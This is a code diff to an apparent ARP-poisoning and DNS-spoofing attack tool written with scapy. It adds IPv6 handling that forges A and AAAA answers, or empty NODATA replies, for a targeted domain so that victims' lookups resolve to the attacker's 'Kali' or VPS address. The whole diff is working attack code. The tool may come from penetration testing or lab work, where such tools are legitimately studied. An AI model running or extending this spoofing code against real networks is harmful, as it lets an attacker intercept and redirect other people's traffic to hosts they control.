@@ -96,12 +96,30 @@ class ArpDnsParams:
     gateway_ip: str
     domain: str
     vps_ip: str
+    ipv6_address: str = ""
     arp_interval_s: float = 2.0
     mac_recheck_interval_s: float = 30.0
 
     @property
     def target_ips(self) -> set[str]:
         return {ip for ip, _ in self.targets}
+
+
+def select_dns_answer(
+    qtype: int, ipv4: str, ipv6: str = ""
+) -> tuple[str, str] | None:
+    """Choose the spoofed answer for a DNS query type.
+
+    * A (1)    -> IPv4 answer (always the Kali/attack IP);
+    * AAAA (28)-> Kali routable IPv6 if present, else NODATA (empty NOERROR)
+                  so dual-stack resolvers fall back to IPv4;
+    * anything else -> None (do not spoof).
+    """
+    if qtype == 1:  # A
+        return ("A", ipv4) if ipv4 else None
+    if qtype == 28:  # AAAA
+        return ("AAAA", ipv6) if ipv6 else ("NODATA", "")
+    return None
 
 
 def _metadata(
@@ -208,18 +226,32 @@ def run_arp_dns_attack(
         qname = dns.qd.qname.decode("utf-8", "replace").rstrip(".").lower()
         if qname != domain:
             return  # everything else is forwarded unchanged by the kernel
+        qtype = int(getattr(dns.qd, "qtype", 1) or 1)
+        answer = select_dns_answer(qtype, params.vps_ip, params.ipv6_address)
+        if answer is None:
+            return
+        kind, value = answer
+        if kind == "NODATA":
+            dns_layer = scapy["DNS"](id=dns.id, qr=1, aa=1, rcode=0, qd=dns.qd)
+        else:
+            dns_layer = scapy["DNS"](
+                id=dns.id,
+                qr=1,
+                aa=1,
+                qd=dns.qd,
+                an=scapy["DNSRR"](
+                    rrname=dns.qd.qname,
+                    type=kind,
+                    ttl=60,
+                    rdata=value,
+                ),
+            )
         spoof = (
             scapy["IP"](src=packet[scapy["IP"]].dst, dst=packet[scapy["IP"]].src)
             / scapy["UDP"](
                 sport=packet[scapy["UDP"]].dport, dport=packet[scapy["UDP"]].sport
             )
-            / scapy["DNS"](
-                id=dns.id,
-                qr=1,
-                aa=1,
-                qd=dns.qd,
-                an=scapy["DNSRR"](rrname=dns.qd.qname, ttl=60, rdata=params.vps_ip),
-            )
+            / dns_layer
         )
         scapy["send"](spoof, iface=params.iface, verbose=False)
 
